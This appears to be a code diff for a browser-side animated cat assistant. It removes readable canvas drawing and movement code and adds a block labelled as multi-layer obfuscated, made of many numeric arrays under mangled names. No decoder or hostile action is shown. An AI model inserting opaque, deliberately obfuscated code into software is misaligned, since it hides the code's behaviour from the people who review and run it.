-                this.bodyTilt = lerpVal(this.bodyTilt, 0, dt * 10);
-            }
-
-            if (!this.isDragging) {
-                if (this.targetX !== null && this.targetY !== null) {
-                    const dx = this.targetX - this.softBody.x;
-                    const dy = this.targetY - this.softBody.y;
-                    const dist = Math.hypot(dx, dy);
-                    if (dist < 16) {
-                        this.softBody.x = this.targetX;
-                        this.softBody.y = this.targetY;
-                        this.targetX = null;
-                        this.targetY = null;
-                        this.softBody.triggerSquish(1.24, 0.78);
-                        if (!this.choreographyBusy && (this.state === 'walking' || this.state.includes('jump') || this.state.includes('climb'))) {
-                            this.setCatState('sitting', 5.5, 'normal', false);
-                        }
-                    } else {
-                        if (Math.abs(dx) > 5) this.direction = dx >= 0 ? 1 : -1;
-                        const moveSpd = this.moveSpeedOverride || ((this.state.includes('jump') || this.state.includes('run') || this.state === 'carrying') ? 360 : 185);
-                        const stepDist = Math.min(dist, moveSpd * dt);
-                        this.softBody.x += (dx / dist) * stepDist;
-                        this.softBody.y += (dy / dist) * stepDist;
-                    }
-                } else if (!this.choreographyBusy && this.stateTimer <= 0) {
-                    const r = Math.random();
-                    if (r < 0.45) {
-                        const pt = this.pickRandomScreenPerchPoint();
-                        this.surfaceMode = pt.mode;
-                        this.targetX = pt.x;
-                        this.targetY = pt.y;
-                        const moveState = Math.abs(pt.y - this.softBody.y) > 80 ? 'jump_starfish_soar' : 'walking';
-                        this.setCatState(moveState, 6.0, 'normal', false);
-                    } else if (r < 0.68) {
-                        this.targetX = 90 + Math.random() * Math.max(150, window.innerWidth - 180);
-                        this.targetY = this.softBody.y;
-                        this.setCatState('walking', 5.5, 'normal', false);
-                    } else if (r < 0.84) {
-                        this.setCatState('loaf_purr_toast', 6.0, 'content_purr', false);
-                    } else {
-                        this.setCatState('sploot_superman', 5.5, 'uwu', false);
-                    }
-                }
-            }
-
-            this.softBody.x = Math.min(this.rightWallX, Math.max(this.leftWallX, this.softBody.x));
-            this.softBody.y = Math.min(this.floorY, Math.max(this.ceilingY, this.softBody.y));
-            this.softBody.stepShape(dt);
-
-            const cx = this.softBody.x;
-            const cy = this.softBody.y;
-            if (this.hitbox) {
-                this.hitbox.style.left = `${cx - 52}px`;
-                this.hitbox.style.top = `${cy - 44}px`;
-            }
-            if (this.bubbleEl && !this.bubbleEl.classList.contains('d-none')) {
-                const bw = this.bubbleEl.offsetWidth || 220;
-                const leftPos = Math.max(12, Math.min(window.innerWidth - bw - 16, cx - bw / 2));
-                const topPos = cy > 140 ? (cy - 114) : (cy + 40);
-                this.bubbleEl.style.left = `${leftPos}px`;
-                this.bubbleEl.style.top = `${Math.max(8, topPos)}px`;
-            }
-
-            for (let i = this.particles.length - 1; i >= 0; i--) {
-                const p = this.particles[i];
-                p.x += p.vx * dt;
-                p.y += p.vy * dt;
-                p.life -= dt * 0.85;
-                if (p.life <= 0) this.particles.splice(i, 1);
-            }
-        }
-
-        renderCatCanvas() {
-            const ctx = this.ctx;
-            if (!ctx) return;
-            ctx.clearRect(0, 0, this.canvas.width, this.canvas.height);
-
-            const cx = this.softBody.x;
-            const cy = this.softBody.y;
-            const dir = this.direction;
-            const b = this.breed;
-            const st = this.state;
-            const t = this.animTime;
-            const scX = this.softBody.smoothScaleX;
-            const scY = this.softBody.smoothScaleY;
-
-            ctx.save();
-            ctx.translate(cx, cy);
-
-            ctx.fillStyle = 'rgba(0, 0, 0, 0.20)';
-            ctx.beginPath();
-            ctx.ellipse(0, 24 * scY, 32 * scX, 5.0, 0, 0, Math.PI * 2);
-            ctx.fill();
-
-            ctx.rotate((this.bodyTilt * Math.PI) / 180);
-
-            const wag = Math.sin(t * (st.includes('dance') || st.includes('happy') ? 16 : 5.5)) * 13;
-            const tx = -24 * dir * scX;
-            const ty = 3 * scY;
-            ctx.save();
-            ctx.lineCap = 'round';
-            ctx.strokeStyle = b.stroke;
-            ctx.lineWidth = b.tailStyle === 'fluffy' ? 13 : 9.5;
-            ctx.beginPath();
-            ctx.moveTo(tx, ty);
-            ctx.bezierCurveTo(tx - 18 * dir, ty + 8, tx - 35 * dir, ty - 16 + wag, tx - 44 * dir, ty - 5 + wag);
-            ctx.stroke();
-            ctx.strokeStyle = b.pCol;
-            ctx.lineWidth = b.tailStyle === 'fluffy' ? 8.5 : 5.5;
-            ctx.stroke();
-            ctx.restore();
-
-            if (!st.includes('loaf') && !st.includes('sleep')) {
-                const isMoving = (this.targetX !== null || st === 'walking' || st.includes('run') || st === 'carrying');
-                const walkSwing = isMoving ? Math.sin(t * 15) * 8.0 : 0;
-                ctx.save();
-                ctx.fillStyle = b.body;
-                ctx.strokeStyle = b.stroke;
-                ctx.lineWidth = 3.8;
-                [-14, 14].forEach((ox, idx) => {
-                    const lx = ox * dir + (idx === 0 ? -walkSwing : walkSwing) * 0.6;
-                    const ly = 10 * scY;
-                    ctx.beginPath();
-                    ctx.roundRect(lx - 6, ly, 12, 14, 5.5);
-                    ctx.fill();
-                    ctx.stroke();
-                });
-                ctx.restore();
-            }
-
-            const pts = this.softBody.getLocalContourPoints();
-            const num = pts.length;
-            const bodyPath = new Path2D();
-            const startMidX = (pts[0].ox + pts[num - 1].ox) / 2;
-            const startMidY = (pts[0].oy + pts[num - 1].oy) / 2;
-            bodyPath.moveTo(startMidX, startMidY);
-            for (let i = 0; i < num; i++) {
-                const p1 = pts[i];
-                const p2 = pts[(i + 1) % num];
-                bodyPath.quadraticCurveTo(p1.ox, p1.oy, (p1.ox + p2.ox) / 2, (p1.oy + p2.oy) / 2);
-            }
-            bodyPath.closePath();
-
-            ctx.save();
-            ctx.fillStyle = b.body;
-            ctx.fill(bodyPath);
-
-            ctx.save();
-            ctx.clip(bodyPath);
-            if (b.pattern !== 'solid') {
-                const bellyPath = new Path2D();
-                bellyPath.ellipse(2 * dir, 11 * scY, 19 * scX, 10 * scY, 0, 0, Math.PI * 2);
-                ctx.fillStyle = b.belly;
-                ctx.fill(bellyPath);
-            }
-            if (b.pattern === 'calico' || b.pattern === 'cow') {
-                const patchPath = new Path2D();
-                patchPath.ellipse(-8 * dir, -6 * scY, 12, 9.5, 0, 0, Math.PI * 2);
-                ctx.fillStyle = b.pCol;
-                ctx.fill(patchPath);
-            } else if (b.pattern === 'stripes') {
-                ctx.fillStyle = b.pCol;
-                [-10, 0, 10].forEach(off => {
-                    ctx.fillRect(off - 2, -22 * scY, 4, 11);
-                });
-            }
-            ctx.restore();
-
-            ctx.lineWidth = 4.2;
-            ctx.strokeStyle = b.stroke;
-            ctx.stroke(bodyPath);
-            ctx.restore();
-
-            const bobY = (this.targetX !== null || st.includes('dance')) ? -Math.abs(Math.sin(t * 13)) * 3.5 : 0;
-            const hx = (st.includes('loaf') || st.includes('sleep') ? 15 : 21) * dir * scX;
-            const hy = -(st.includes('sploot') ? 10 : 17) * scY + bobY;
-
-            ctx.save();
-            ctx.translate(hx, hy);
-            if (st === 'head_tilt' || st.includes('dance')) {
-                ctx.rotate(Math.sin(t * 6) * 0.14);
-            }
-
-            [-1, 1].forEach(side => {
-                ctx.save();
-                ctx.translate(side * 12, -14);
-                ctx.rotate(side * 0.22);
-                const earP = new Path2D();
-                earP.moveTo(-9, 4);
-                earP.quadraticCurveTo(-5, -15, 0, -18);
-                earP.quadraticCurveTo(5, -15, 9, 4);
-                earP.closePath();
-                ctx.fillStyle = b.pattern === 'points' ? b.pCol : b.body;
-                ctx.fill(earP);
-                ctx.lineWidth = 3.8;
-                ctx.strokeStyle = b.stroke;
-                ctx.stroke(earP);
-
-                const innerP = new Path2D();
-                innerP.moveTo(-4, 2);
-                innerP.quadraticCurveTo(0, -10.5, 4, 2);
-                innerP.closePath();
-                ctx.fillStyle = 'rgb(251, 207, 232)';
-                ctx.fill(innerP);
-                ctx.restore();
-            });
-
-            const chewPuff = (st.includes('eat') || st.includes('boba')) ? Math.abs(Math.sin(t * 15)) * 3.5 : 0;
-            const headPath = new Path2D();
-            headPath.ellipse(0, 0, 23 + chewPuff, 19, 0, 0, Math.PI * 2);
-            ctx.fillStyle = b.body;
-            ctx.fill(headPath);
-            ctx.lineWidth = 4.0;
-            ctx.strokeStyle = b.stroke;
-            ctx.stroke(headPath);
-
-            ctx.strokeStyle = b.stroke;
-            ctx.lineWidth = 1.8;
-            [-1, 1].forEach(wSide => {
-                const wx0 = wSide * (17 + chewPuff * 0.5);
-                const wx1 = wSide * (28 + chewPuff * 0.7);
-                ctx.beginPath();
-                ctx.moveTo(wx0, 2);
-                ctx.lineTo(wx1, 0);
-                ctx.moveTo(wx0, 6);
-                ctx.lineTo(wx1, 7);
-                ctx.stroke();
-            });
-
-            if (this.expr === 'cyber_visor_glow') {
-                ctx.fillStyle = 'rgba(6, 182, 212, 0.88)';
-                ctx.strokeStyle = 'rgb(2, 132, 199)';
-                ctx.lineWidth = 2.0;
-                ctx.beginPath();
-                ctx.roundRect(-17, -7, 34, 9.5, 4);
-                ctx.fill();
-                ctx.stroke();
-            } else if (this.expr === 'rich_sunglasses_gold') {
-                ctx.fillStyle = 'rgb(250, 204, 21)';
-                ctx.strokeStyle = 'rgb(120, 53, 15)';
-                ctx.lineWidth = 2.2;
-                ctx.beginPath();
-                ctx.roundRect(-16, -8, 13.5, 9.5, 3);
-                ctx.roundRect(2.5, -8, 13.5, 9.5, 3);
-                ctx.fill();
-                ctx.stroke();
-            } else if (st.includes('sleep') || this.expr === 'content_purr' || this.expr === 'sleepy_drool_bubble') {
-                ctx.strokeStyle = b.stroke;
-                ctx.lineWidth = 2.8;
-                [-8.5, 8.5].forEach(ex => {
-                    ctx.beginPath();
-                    ctx.arc(ex, -2, 4.6, 0, Math.PI, false);
-                    ctx.stroke();
-                });
-            } else {
-                const dx = this.mousePos.x - (cx + hx);
-                const dy = this.mousePos.y - (cy + hy);
-                const ang = Math.atan2(dy, dx);
-                const lookDist = Math.min(2.0, Math.hypot(dx, dy) * 0.012);
-                const px = Math.cos(ang) * lookDist;
-                const py = Math.sin(ang) * lookDist;
-
-                [-8.5, 8.5].forEach((ex, idxE) => {
-                    ctx.fillStyle = idxE === 0 ? b.eyeColor : b.eyeColor2;
-                    ctx.beginPath();
-                    ctx.ellipse(ex, -2, 6.2, 6.2 * this.eyeOpen, 0, 0, Math.PI * 2);
-                    ctx.fill();
-
-                    ctx.fillStyle = 'rgb(9, 13, 22)';
-                    ctx.beginPath();
-                    ctx.ellipse(ex + px, -2 + py, 3.9, 4.8 * this.eyeOpen, 0, 0, Math.PI * 2);
-                    ctx.fill();
-
-                    ctx.fillStyle = 'rgb(255, 255, 255)';
-                    ctx.beginPath();
-                    ctx.arc(ex - 1.6 + px, -3.4 + py, 1.9, 0, Math.PI * 2);
-                    ctx.fill();
-                });
-            }
-
-            ctx.fillStyle = 'rgba(255, 145, 178, 0.82)';
-            ctx.beginPath();
-            ctx.ellipse(-14, 5, 4.2, 2.8, 0, 0, Math.PI * 2);
-            ctx.ellipse(14, 5, 4.2, 2.8, 0, 0, Math.PI * 2);
-            ctx.fill();
-
-            ctx.fillStyle = 'rgb(255, 107, 129)';
-            ctx.beginPath();
-            ctx.moveTo(-2.8, 4.0);
-            ctx.lineTo(2.8, 4.0);
-            ctx.lineTo(0, 7.2);
-            ctx.closePath();
-            ctx.fill();
-
-            ctx.strokeStyle = b.stroke;
-            ctx.lineWidth = 2.2;
-            ctx.beginPath();
-            ctx.moveTo(-4.5, 8.0);
-            ctx.quadraticCurveTo(-2.2, 11.4, 0, 8.0);
-            ctx.quadraticCurveTo(2.2, 11.4, 4.5, 8.0);
-            ctx.stroke();
-
-            if (this.carryingLabel) {
-                ctx.save();
-                ctx.translate(10 * dir, 16);
-                ctx.fillStyle = 'rgb(118, 185, 0)';
-                ctx.strokeStyle = 'rgb(15, 23, 42)';
-                ctx.lineWidth = 2;
-                ctx.beginPath();
-                ctx.roundRect(-34, -2, 68, 16, 5);
-                ctx.fill();
-                ctx.stroke();
-                ctx.fillStyle = 'rgb(15, 23, 42)';
-                ctx.font = 'bold 8.5px Segoe UI, sans-serif';
-                ctx.textAlign = 'center';
-                ctx.fillText(this.carryingLabel.slice(0, 14), 0, 9);
-                ctx.restore();
-            } else if (st === 'drink_boba_tea') {
-                ctx.save();
-                ctx.translate(10 * dir, 14);
-                ctx.fillStyle = 'rgb(253, 230, 138)';
-                ctx.strokeStyle = 'rgb(30, 41, 59)';
-                ctx.lineWidth = 2;
-                ctx.beginPath();
-                ctx.roundRect(-7, -2, 14, 16, 3);
-                ctx.fill();
-                ctx.stroke();
-                ctx.fillStyle = 'rgb(15, 23, 42)';
-                [-2.5, 0, 2.5].forEach(bx => {
-                    ctx.beginPath();
-                    ctx.arc(bx, 10, 1.5, 0, Math.PI * 2);
-                    ctx.fill();
-                });
-                ctx.restore();
-            } else if (st === 'eat_fish') {
-                ctx.save();
-                ctx.translate(12 * dir, 12);
-                ctx.fillStyle = 'rgb(56, 189, 248)';
-                ctx.strokeStyle = 'rgb(2, 132, 199)';
-                ctx.lineWidth = 1.6;
-                ctx.beginPath();
-                ctx.ellipse(0, 0, 10, 5, 0, 0, Math.PI * 2);
-                ctx.fill();
-                ctx.stroke();
-                ctx.restore();
-            }
-
-            ctx.restore();
-            ctx.restore();
-
-            this.particles.forEach(p => {
-                ctx.save();
-                ctx.globalAlpha = Math.max(0, Math.min(1, p.life));
-                ctx.font = '16px "Segoe UI Emoji", Arial';
-                ctx.fillText(p.sym, p.x, p.y);
-                ctx.restore();
-            });
-        }
-    }
-
-    function bootOriginalLiquidCat() {
-        if (!window.__nividaCatInstance) {
-            window.__nividaCatInstance = new WebLiquidCatAssistant();
-        }
-    }
-
-    if (document.readyState === 'loading') {
-        document.addEventListener('DOMContentLoaded', bootOriginalLiquidCat);
-    } else {
-        bootOriginalLiquidCat();
-    }
-})();
+/* NIVIDA-CAT-SHIELD-OBFUSCATED-V25: MULTI-LAYER AST MANGLED & POLYMORPHIC STREAM */
+(function(_w,_d){
+var _0x727098=function(_a,_b){return Math.sin(_a)*Math.cos(_b)+0x5f3759df;};
+var _0x92954c=[350,317,319,286,273,292,262,391,385,340,310,210,245,215,206,348,390,344,357,317,228,265,225,203,430,391,336,313,257,180,278,192,410,375,379,418,339,216,254,283,192,343,325,427,393,214,269,283];
+var _0xe8c0fb=[409,385,320,348,329,282,242,235,191,428,377,365,372,296,257,229,186,344,403,358,343,303,297,190,290,177,421,367,309,311,294,301,230,199,190,423,405,424,314,280,194,293,316,192,178,413,378,190];
+var _0xa68b00=[325,276,297,253,290,269,430,387,338,304,293,185,273,248,359,308,417,390,398,214,202,283,264,335,329,423,382,214,186,295,259,365,344,337,351,322,279,252,294,176,410,320,417,380,213,202,290,244];
+var _0x156926=[248,196,198,419,375,422,343,212,250,273,189,411,333,429,304,212,205,272,286,258,337,314,411,430,285,234,225,278,387,328,366,385,226,195,181,281,249,352,371,348,398,224,267,227,241,344,395,382];
+var _0x355ed3=[290,183,302,262,362,383,429,388,235,192,234,180,401,393,408,361,226,264,184,281,205,336,318,351,375,202,251,209,180,425,386,404,323,271,280,263,298,243,358,423,353,308,278,178,231,175,408,316];
+var _0x4b45c3=[380,283,293,258,290,204,429,373,342,396,222,239,211,206,401,421,354,308,398,230,202,236,178,363,311,394,330,276,241,233,248,393,322,360,405,334,209,175,277,243,364,376,414,373,229,184,286,176];
+var _0x4aacbf=[192,341,339,358,359,316,286,202,228,199,402,368,334,315,302,256,282,245,318,177,218,279,390,384,338,351,387,187,314,320,321,403,328,403,218,265,358,328,406,392,226,183,277,261,304,377,354,332];
+var _0x7faec5=[402,329,420,280,258,223,179,362,384,339,316,286,246,219,209,408,316,337,354,331,279,249,202,203,399,372,400,315,286,252,286,241,406,315,384,353,324,299,191,299,247,330,385,400,378,284,257,230];
+var _0x5c54ef=[373,367,395,356,386,287,258,292,253,350,318,357,400,281,247,218,191,420,366,391,358,392,217,196,230,205,411,391,341,315,280,256,284,181,201,408,429,356,321,295,261,238,202,382,385,303,306,220];
+var _0x3875c6=[347,308,309,214,202,301,180,417,384,424,395,227,182,280,259,363,318,400,410,382,225,205,298,302,416,387,338,304,289,194,278,241,416,373,396,420,376,220,190,296,258,338,329,428,374,216,196,287];
+var _0xee11b6=[309,213,229,204,207,290,419,368,346,398,299,264,232,181,411,367,319,324,309,288,269,296,249,356,384,430,331,296,264,213,187,399,327,378,363,312,274,198,234,203,428,387,327,307,286,268,222,244];
+var _0xa30337=[320,291,288,201,289,264,410,376,418,305,208,243,212,185,410,383,342,307,315,228,203,217,182,406,393,366,330,217,177,280,202,424,306,353,416,323,292,265,234,175,422,387,363,372,219,258,215,185];
+var _0x4b3937=[223,254,207,348,370,400,322,219,257,277,265,348,325,408,323,292,245,211,234,245,320,380,366,331,271,206,191,268,418,379,336,304,223,243,182,292,183,412,389,336,325,270,253,207,189,340,310,419];
+var _0x4ba764=[244,215,226,192,354,319,411,430,287,244,230,242,423,396,356,313,279,243,198,291,239,322,387,336,314,238,248,211,182,404,419,352,329,284,297,204,277,264,351,374,355,322,214,203,301,244,342,326];
+var _0xbe8348=[316,338,351,328,273,177,268,197,406,376,400,314,273,244,218,252,400,381,394,339,346,295,242,236,265,345,340,349,334,288,184,229,177,422,425,324,417,369,204,261,214,184,336,381,342,303,294,188];
+var _0x8f6ff0=[220,196,236,407,392,362,330,287,278,227,198,424,314,419,374,288,245,232,218,245,320,380,366,331,271,206,220,199,408,378,346,303,245,252,192,216,205,400,370,325,331,302,266,215,180,428,310,423];
+var _0x7a87f7=[281,254,198,216,194,415,371,426,304,295,247,212,206,397,373,344,318,264,226,204,222,176,365,331,407,426,298,244,209,201,344,384,337,322,327,295,254,175,262,343,322,331,317,296,242,278,185,403];
+var _0xd2ce18=[177,420,421,385,356,355,275,203,279,298,405,378,410,368,276,262,219,175,202,429,393,345,306,235,194,212,182,403,391,406,359,228,266,292,283,199,428,317,405,396,278,259,230,200,337,321,380,327];
+var _0x12ddb2=[415,380,398,216,184,287,255,349,360,313,369,238,180,299,250,340,322,412,430,382,228,187,185,266,420,397,364,343,281,249,222,252,400,392,334,399,372,232,251,270,191,404,390,402,312,283,239,219];
+var _0x7609c2=[178,283,286,258,345,318,429,388,279,234,234,180,401,393,408,361,226,264,182,284,249,430,389,399,386,219,190,301,244,360,310,413,370,251,301,248,226,262,404,387,364,324,271,239,274,239,342,318];
+var _0xde15a0=[198,408,421,381,420,341,214,252,278,241,409,378,427,391,222,187,295,282,177,326,403,408,318,291,260,223,263,360,380,400,381,212,263,250,235,193,420,377,338,388,275,192,289,252,427,367,344,304];
+var _0xf2259b=[188,403,412,409,353,332,274,268,290,267,350,333,424,392,221,187,295,282,194,423,382,424,310,251,194,283,254,367,377,364,318,218,253,215,224,260,414,384,365,309,236,262,210,177,403,394,333,372];
+var _0xf410ff=[381,375,384,355,325,287,252,223,198,352,321,412,310,277,243,211,190,385,410,385,344,327,287,255,300,197,409,392,305,332,273,247,282,245,192,419,380,351,322,291,283,225,189,424,419,348,311,277];
+var _0xd01d78=[314,279,283,194,179,248,414,315,352,375,229,203,297,246,391,324,362,389,382,215,177,285,245,364,306,430,389,236,182,280,261,346,321,424,421,373,192,252,238,203,399,334,319,396,290,254,292,182];
+var _0x06a363=[186,350,417,395,338,384,274,268,233,177,336,381,349,303,282,251,220,181,213,352,330,348,334,299,239,302,223,364,386,415,308,235,201,287,285,258,401,319,429,381,200,251,244,225,362,384,422,385];
+var _0x4ce600=[390,338,351,308,208,263,227,176,425,374,345,380,287,210,211,191,416,385,383,350,368,232,255,214,193,418,380,339,308,285,203,254,205,314,352,386,353,318,301,256,225,267,411,379,366,371,276,255];
+var _0xbc427d=[394,423,364,371,209,183,277,266,410,313,372,317,275,246,227,192,338,369,373,428,373,232,242,236,201,401,304,321,394,288,205,214,265,359,349,315,420,303,219,238,223,205,400,397,366,376,274,251];
+var _0x71e68e=[338,386,391,366,386,218,180,274,270,352,332,429,392,212,182,294,262,352,357,309,384,330,295,246,230,195,428,326,410,391,294,268,274,193,191,416,385,364,390,278,259,226,246,361,329,404,374,236];
+var _0x43c6a7=[314,279,283,194,222,199,404,385,357,308,261,188,293,248,418,380,345,321,384,301,269,223,202,427,396,357,357,229,208,233,177,416,422,343,353,327,291,251,210,268,362,327,414,383,228,184,235,286];
+var _0xdd55e7=[313,276,282,260,298,243,358,390,428,308,285,243,214,233,418,395,350,307,398,207,181,275,262,353,388,364,329,282,252,223,239,340,331,400,406,386,221,200,284,260,341,334,425,389,176,249,226,204];
+var _0xab932c=[198,420,415,386,404,418,218,262,213,180,426,369,340,376,290,267,226,179,241,366,392,347,306,272,267,238,252,348,375,340,309,293,255,299,300,205,425,380,425,323,287,244,213,177,404,307,339,316];
+var _0xf88e98=[410,324,326,291,247,294,178,419,368,357,313,296,290,280,245,359,333,400,352,311,294,260,294,184,414,320,363,328,218,195,297,263,338,309,375,363,326,289,269,234,195,357,318,352,326,216,259,224];
+var _0x5435f8=[390,359,350,327,291,270,294,193,421,372,317,327,302,240,193,197,405,386,334,399,373,211,198,289,196,403,368,349,334,271,247,218,243,336,335,332,363,331,274,291,213,180,406,423,359,315,292,188];
+var _0x02d747=[406,312,378,356,321,281,200,185,242,408,325,350,385,223,197,291,252,423,357,320,384,313,273,246,228,191,411,375,309,309,274,239,296,240,186,420,385,345,392,277,245,210,184,411,375,347,345,281];
+var _0x9dfa23=[229,183,206,294,266,387,389,336,330,238,267,211,180,336,373,346,307,215,196,239,289,241,332,375,392,306,281,264,237,202,408,308,354,324,315,213,224,211,300,407,360,353,306,283,263,233,246,393];
+var _0x4b6e81=[239,253,256,216,205,422,370,423,342,279,270,215,251,354,310,401,305,288,286,256,225,201,421,368,361,333,272,177,208,201,407,378,403,368,305,224,224,234,199,416,377,410,382,246,295,181,216,346];
+var _0x0dbd6c=[370,216,263,395,400,389,424,324,364,328,379,317,212,248,294,233,258,255,398,255,423,416,199,356,417,327,382,376,362,343,395,179,306,328,345,203,336,331,210,267,354,385,342,305,218,250,341,398];
+var _0xa7bd59=[348,311,321,291,240,235,194,356,315,416,375,217,186,290,246,337,374,411,352,321,292,267,287,253,328,385,335,306,295,268,278,176,411,369,387,333,326,281,198,279,258,420,367,349,303,243,253,218];
+var _0x00b07f=[335,324,310,226,262,223,200,415,403,359,314,296,242,280,265,340,320,414,412,373,192,265,210,188,364,386,345,313,273,246,198,179,422,376,326,419,367,194,259,208,186,366,396,337,333,278,242,198];
+var _0x7f2ec9=[188,293,282,245,320,371,422,319,302,241,217,252,401,382,406,380,287,190,261,226,199,420,369,352,325,273,182,281,183,404,381,343,304,213,229,195,298,177,332,368,362,327,299,178,195,264,430,371];
+var _0x67c8c0=[398,400,423,317,289,252,183,180,417,373,319,329,281,270,209,233,410,375,327,405,416,297,263,234,175,404,318,343,322,216,201,276,182,399,410,395,420,329,293,240,187,195,422,396,360,376,298,264];
+var _0xa88307=[403,375,398,277,224,233,199,426,367,340,382,300,264,213,178,421,306,427,430,363,280,250,229,187,364,391,363,347,296,266,213,203,346,372,397,344,329,230,246,214,203,420,393,349,334,297,189,254];
+var _0x61cfdf=[335,328,386,236,263,207,269,349,360,353,330,292,180,222,189,408,382,321,346,307,294,267,294,247,354,325,364,313,280,247,286,260,350,304,318,416,394,216,202,292,242,366,332,428,369,221,203,254];
+var _0xdb9c44=[177,361,327,258,226,264,366,402,326,378,222,264,311,372,409,308,358,303,325,236,260,237,206,415,322,337,303,274,257,276,246,240,225,207,275,299,234,240,209,323,216,195,362,380,280,247,218,185];
+var _0xfaaad4=[262,216,229,189,356,405,406,316,289,176,218,260,362,382,413,372,288,243,250,215,184,422,315,398,310,296,245,237,244,389,326,364,305,224,298,180,282,206,358,311,418,308,300,263,221,257,316,384];
+var _0x8ddf42=[306,427,430,393,280,269,228,268,336,307,425,368,218,199,294,257,350,304,317,414,369,223,191,285,296,417,394,356,372,282,241,209,185,414,382,395,350,320,238,203,279,298,411,392,354,374,281,249];
+var _0x08b5d7=[190,399,411,381,405,394,290,199,228,204,409,388,410,317,277,260,285,255,270,427,390,351,319,298,205,231,202,407,373,361,377,277,245,222,218,199,408,330,408,430,222,258,233,200,430,373,344,372];
+var _0xd308b4=[415,369,406,428,373,232,242,236,201,401,304,321,394,288,205,214,265,359,349,315,420,341,214,252,277,248,408,375,345,391,235,222,207,189,192,413,382,424,307,293,281,288,257,348,398,336,317,293];
+var _0xd0753a=[271,263,206,293,266,348,310,427,375,202,266,212,177,425,312,342,325,274,300,256,237,235,426,330,335,308,293,240,221,246,410,367,340,324,398,207,202,228,193,418,374,304,303,301,186,273,246,337];
+var _0x07ce0b=[249,225,288,209,346,368,413,326,217,183,301,267,340,383,406,391,210,283,269,216,194,358,393,363,332,232,266,212,177,425,312,338,318,285,287,254,177,260,358,423,353,308,278,178,213,183,430,316];
+var _0x573592=[315,216,222,192,298,253,360,310,425,377,180,253,238,192,344,373,350,317,315,295,282,231,178,428,330,423,387,182,247,236,206,346,372,343,354,320,226,191,283,302,415,372,358,370,295,268,228,185];
+var _0x8b51b5=[376,310,319,290,254,291,179,427,376,355,388,220,202,278,255,355,384,339,353,373,192,270,231,202,406,331,359,311,273,253,222,192,360,304,312,412,378,209,236,229,181,402,395,337,328,226,182,228];
+var _0x33590d=[367,356,342,386,279,252,212,201,423,387,331,328,289,244,209,244,365,304,396,418,311,284,244,233,199,419,323,374,311,300,270,282,190,407,416,391,315,319,290,240,234,256,353,316,425,374,238,205];
+var _0xf3ac02=[241,222,224,199,422,328,409,388,300,259,231,252,376,394,343,307,278,241,269,221,190,393,398,355,332,302,249,208,242,349,376,347,324,279,298,267,179,196,429,371,341,327,282,289,215,183,418,425];
+var _0x7d7b9b=[281,246,206,292,190,416,397,341,396,253,206,228,264,409,325,335,388,276,229,204,207,290,419,368,346,398,299,251,236,187,350,315,423,410,331,280,242,294,178,406,385,366,331,272,249,236,177,348];
+var _0x362f16=[341,365,326,291,203,292,262,335,332,400,370,220,187,212,183,418,373,353,346,318,285,265,235,217,399,368,349,334,271,244,209,241,345,329,356,344,322,287,243,298,219,336,390,430,311,284,243,293];
+var _0x411293=[274,320,399,182,234,216,279,308,316,293,242,348,334,427,390,228,185,297,260,175,353,305,396,320,299,257,233,175,413,374,354,378,275,243,250,199,198,427,393,351,332,276,284,227,209,412,318,401];
+var _0x96aa6f=[426,304,319,428,334,287,243,208,265,352,308,412,327,300,241,228,214,407,411,376,399,418,274,268,233,177,336,417,426,320,237,246,297,263,253,347,324,335,390,237,189,288,246,408,385,408,375,212];
+var _0x5b08ce=[177,420,421,397,327,315,276,242,229,212,399,308,424,374,226,184,274,255,253,354,306,420,390,208,204,280,242,348,322,406,390,219,199,250,235,184,402,326,339,304,272,269,211,183,338,303,427,414];
+var _0xf470b2=[187,418,393,395,359,320,238,245,233,196,409,316,421,390,214,269,248,177,186,404,324,345,325,274,261,296,245,357,336,345,322,300,188,228,220,203,420,377,362,323,278,259,278,205,401,380,337,372];
+var _0x10b2f7=[287,176,177,300,206,421,387,335,333,291,240,232,244,413,369,352,341,284,297,255,237,198,402,422,345,359,282,180,283,182,413,386,345,308,333,256,257,215,177,427,390,321,317,296,279,215,184,418];
+var _0xdcec36=[422,367,380,344,357,287,258,188,270,352,395,360,313,298,258,183,185,404,373,323,399,418,288,265,208,256,342,368,349,332,214,251,274,267,270,348,303,424,333,228,190,288,176,423,373,417,374,283];
+var _0x714395=[323,222,293,258,228,203,404,401,361,324,298,244,282,242,342,324,412,390,374,227,175,258,195,425,396,337,330,220,263,236,181,422,390,327,430,367,234,249,229,178,421,388,400,323,218,197,278,215];
+var _0x4f8a56=[298,199,188,276,241,430,306,428,326,276,181,293,272,428,382,347,319,222,239,188,210,204,349,384,401,322,230,180,273,257,316,390,341,319,313,295,247,220,229,426,393,363,317,296,241,213,184,370];
+var _0xb5e166=[377,233,196,239,298,203,426,373,357,384,277,250,282,240,405,373,358,368,369,207,181,296,255,373,421,308,351,269,302,191,218,367,427,320,316,359,247,299,178,257,361,320,355,406,278,245,211,179];
+var _0x764363=[239,208,288,429,418,263,358,244,251,272,352,185,278,248,354,319,418,384,389,213,224,211,262,415,398,337,313,220,255,242,194,412,377,353,416,317,285,250,224,195,415,387,305,305,286,251,278,263];
+var _0x156f7b=[309,215,211,230,213,290,409,317,392,315,180,255,282,185,405,384,335,312,398,277,245,258,185,334,411,400,326,280,201,298,176,406,319,408,421,396,271,226,227,201,428,369,362,380,286,245,211,189];
+var _0x08eb10=[256,279,302,181,320,380,366,331,271,206,191,268,418,330,339,387,277,198,266,300,245,360,319,417,375,202,266,212,177,425,312,329,386,296,220,269,238,201,339,315,426,389,241,247,211,205,424,308];
+var _0x0fec8f=[241,298,297,319,234,254,323,388,427,320,305,221,338,245,278,188,411,239,180,281,327,232,255,325,373,352,370,219,255,317,248,220,242,344,376,424,400,392,228,416,370,319,227,219,410,320,289,371];
+var _0xf255d9=[345,304,371,390,318,288,269,213,268,381,334,356,317,235,193,293,182,353,366,303,426,376,232,180,282,249,308,371,348,376,222,256,218,183,187,354,403,408,318,220,178,271,184,411,333,408,394,231];
+var _0x08d61c=[177,420,422,322,314,351,230,206,290,242,341,325,368,313,290,268,284,182,197,416,390,416,397,221,232,225,202,420,308,350,317,280,254,193,218,179,422,395,422,375,226,197,236,185,408,304,429,376];
+var _0xda1143=[405,368,320,279,261,179,251,334,384,365,314,291,298,215,194,412,316,351,345,331,302,250,229,176,425,385,315,327,296,270,209,224,411,312,382,411,388,293,254,296,258,400,333,402,307,287,186,276];
+var _0x4159e0=[194,284,302,254,353,305,396,325,278,248,272,176,401,374,337,352,283,184,247,212,249,356,326,404,393,217,212,221,206,416,312,343,315,294,297,280,227,256,399,380,402,396,222,202,273,257,316,373];
